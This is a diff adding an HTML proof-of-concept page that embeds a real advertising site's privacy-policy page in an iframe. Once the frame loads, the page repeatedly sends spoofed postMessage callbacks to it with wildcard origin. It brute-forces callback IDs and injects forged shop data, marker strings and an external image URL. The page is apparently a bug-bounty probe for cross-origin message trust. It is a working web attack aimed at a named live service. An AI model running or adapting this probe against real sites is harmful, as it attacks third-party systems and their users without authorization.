@@ -1,0 +1,33 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<title>intent-27592 PIA callback probe v2 (policy route)</title>
+<h1>intent-27592: PIA __callback_id probe on account-center v2 policy route (markers only)</h1>
+<iframe id="f" src="https://ads.tiktok.com/i18n/official/policy/privacy" width="900" height="500"></iframe>
+<pre id="log"></pre>
+<script>
+const log = m => { document.getElementById('log').textContent += m + "\n"; };
+const f = document.getElementById('f');
+let fired = false;
+function fire(tag) {
+  const w = f.contentWindow;
+  for (let round = 0; round < 40; round++) {
+    setTimeout(() => {
+      for (let id = 1023; id <= 1060; id++) {
+        const msg = {
+          __callback_id: String(id),
+          __params: {
+            code: 1,
+            msg: "m27592",
+            data: { data: { shop_name: "M27592_SHOP", shop_code: "M27592_CODE", shop_avatar: "https://tanknight.blog/m27592.png", promote_adv_id: "M27592_ADV", currency: "M27592_CUR", marker: "M27592_" + id } }
+          }
+        };
+        try { w.postMessage(msg, '*'); } catch (e) {}
+      }
+    }, round * 200);
+  }
+  log('fired ' + tag + ' @ ' + Date.now());
+}
+f.addEventListener('load', () => { if (!fired) { fired = true; log('frame load @ ' + Date.now()); fire('onload'); } });
+setTimeout(() => { if (!fired) { fired = true; log('timeout fire'); fire('timeout'); } }, 5000);
+log('probe v2 ready');
+</script>
